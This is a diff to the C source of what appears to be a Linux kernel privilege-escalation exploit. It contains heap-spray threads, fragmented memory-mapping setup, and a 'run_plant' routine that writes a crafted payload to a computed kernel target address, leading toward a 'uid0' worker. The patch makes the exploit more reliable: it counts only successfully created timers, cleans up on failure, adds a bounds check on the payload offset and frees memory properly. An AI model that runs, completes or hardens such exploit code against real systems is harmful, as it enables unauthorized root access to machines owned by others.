@@ -314,6 +314,7 @@ static int g_prefill_n;
 static void prefill_timers(int n)
 {
     struct sigevent ev;
+    int made = 0;
 
     g_prefill = calloc((size_t)n, sizeof(*g_prefill));
     if (!g_prefill)
@@ -323,26 +324,37 @@ static void prefill_timers(int n)
     for (int i = 0; i < n; i++) {
         if (timer_create(CLOCK_MONOTONIC, &ev, &g_prefill[i]))
             break;
+        made++;
     }
-    g_prefill_n = n;
+    /* 创建失败后只统计真正创建成功的 timer_t，避免后续使用未初始化项。 */
+    g_prefill_n = made;
 }
 
 static int prepare_fragmented_range(void)
 {
     size_t len = (size_t)VMA_COUNT * PAGE;
     int fd = (int)syscall(SYS_memfd_create, "vma-page", 1);
-    void *base;
-    if (fd < 0 || ftruncate(fd, PAGE)) return -1;
+    void *base = MAP_FAILED;
+    if (fd < 0 || ftruncate(fd, PAGE))
+        goto fail;
     base = mmap(NULL, len, PROT_NONE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
-    if (base == MAP_FAILED) return -1;
+    if (base == MAP_FAILED)
+        goto fail;
     for (unsigned long i = 0; i < VMA_COUNT; i++) {
         void *want = (char *)base + i * PAGE;
         if (mmap(want, PAGE, PROT_READ, MAP_SHARED | MAP_FIXED, fd, 0) != want)
-            return -1;
+            goto fail;
     }
     close(fd);
     g_frag_base = base; g_frag_len = len;
     return 0;
+
+fail:
+    if (base != MAP_FAILED)
+        munmap(base, len);
+    if (fd >= 0)
+        close(fd);
+    return -1;
 }
 
 static int locker_fn(void *x)
@@ -708,6 +720,7 @@ static void *spray_thread(void *x)
 {
     struct spray_arg *a = x;
     int w = 0;
+    if (a->sock_count < 1) return NULL;
 
     pin(a->cpu);
     while (!atomic_load(&g_burst))
@@ -813,6 +826,13 @@ static void run_plant(unsigned long long target, int tag,
            tag, V, V + 0x78, pfn, slab_pfn, slide, free_seen, nrec, slab_own);
 
     size_t off = (size_t)((V & 0x1fff) + 0x78);
+    /* build_zero writes 8 bytes at off+0x10; keep the whole store inside SOCKBUF */
+    if (off + 0x18 > SOCKBUF) {
+        trace_stop();
+        logf("[-] plant%d V offset %#zx out of sockbuf; holding zombie\n", tag, off);
+        g_held++;
+        return;
+    }
     unsigned char *payload = malloc(SOCKBUF);
     if (!payload) park_forever("payload alloc failed");
     build_zero(payload, off, target);
@@ -1097,7 +1117,11 @@ static int uid0_worker_main(int argc, char **argv)
 
     raw = malloc(48u << 20);
     evs = malloc(sizeof(*evs) * 400000);
-    if (!raw || !evs) return 1;
+    if (!raw || !evs) {
+        free(raw);
+        free(evs);
+        return 1;
+    }
     if (argc > 2 && !strcmp(argv[1], "cpu")) g_cpu = atoi(argv[2]);
 
     if (argv[0] && argv[0][0] == '\0')
